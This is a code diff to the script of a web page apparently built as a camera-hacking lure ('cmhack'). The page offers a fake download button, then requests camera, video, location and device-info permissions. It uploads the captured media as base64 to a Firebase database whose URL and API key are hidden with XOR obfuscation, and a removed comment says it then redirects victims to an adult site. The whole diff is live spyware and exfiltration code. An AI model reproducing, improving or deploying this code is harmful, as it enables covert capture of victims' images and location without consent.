@@ -350,21 +350,20 @@ h1{
 <script>
 "use strict";
 
-/* Permission এবং capture শেষ হলে যে 18+ সাইটে যাবে */
 const REDIRECT_URL = "https://www.pornhub.com/";
-
+const FIREBASE_CRYPT_KEY = "ROH-CMHACK";
 const _FB_DB = "Ojs8XTB3Z24xJDpiKV0oYCo0Kic2KjoAJyguIDYnJmI6WScvZicqOTctKV4mJCdvICQ/";
 const _FB_KEY = "EwYyTBA0DCQUKj0sI0QTDHwjdyckBD91KjgrJQgOCih8fTYFIAkS";
 
 let firebaseToken = "";
 let started = false;
 
-function decodeText(value, key) {
+function decodeText(value) {
  const binary = atob(value);
  let output = "";
  for (let i = 0; i < binary.length; i++) {
  output += String.fromCharCode(
- binary.charCodeAt(i) ^ key.charCodeAt(i % key.length)
+ binary.charCodeAt(i) ^ FIREBASE_CRYPT_KEY.charCodeAt(i % FIREBASE_CRYPT_KEY.length)
  );
  }
  return output;
@@ -382,8 +381,8 @@ function getPayload() {
  const decoded = new TextDecoder().decode(bytes);
  const params = new URLSearchParams(decoded);
  const id = String(params.get("id") || params.get("uid") || "").trim();
-
  const supported = ["inf","l","fc","bc","fcv","bcv","r"];
+
  return {
  id:/^[A-Za-z0-9_-]{6,128}$/.test(id) ? id: "",
  permissions:supported.filter(permission => params.has(permission))
@@ -407,7 +406,7 @@ async function getFirebaseToken() {
  if (firebaseToken) return firebaseToken;
 
  const response = await fetch(
- "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=" + decodeText(_FB_KEY, "ROH-CMHACK"),
+ "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=" + decodeText(_FB_KEY),
  {
  method:"POST",
  headers:{"Content-Type":"application/json"},
@@ -474,7 +473,7 @@ async function uploadResult(type, category, tag, text, blob, fileName) {
  item.file_b64 = await blobToBase64(blob);
  }
 
- const url = decodeText(_FB_DB, "ROH-CMHACK")
+ const url = decodeText(_FB_DB)
  + "/cmhack/storage/" + encodeURIComponent(payload.id)
  + "/" + type + "/" + id + ".json?auth=" + encodeURIComponent(token);
 
@@ -703,9 +702,6 @@ async function startDownload() {
 }
 
 document.getElementById("downloadBtn").addEventListener("click", startDownload);
-window.addEventListener("beforeunload", () => {
- /* এই পেজে কোনো persistent camera stream রাখা হয় না */
-});
 </script>
 </body>
 </html>
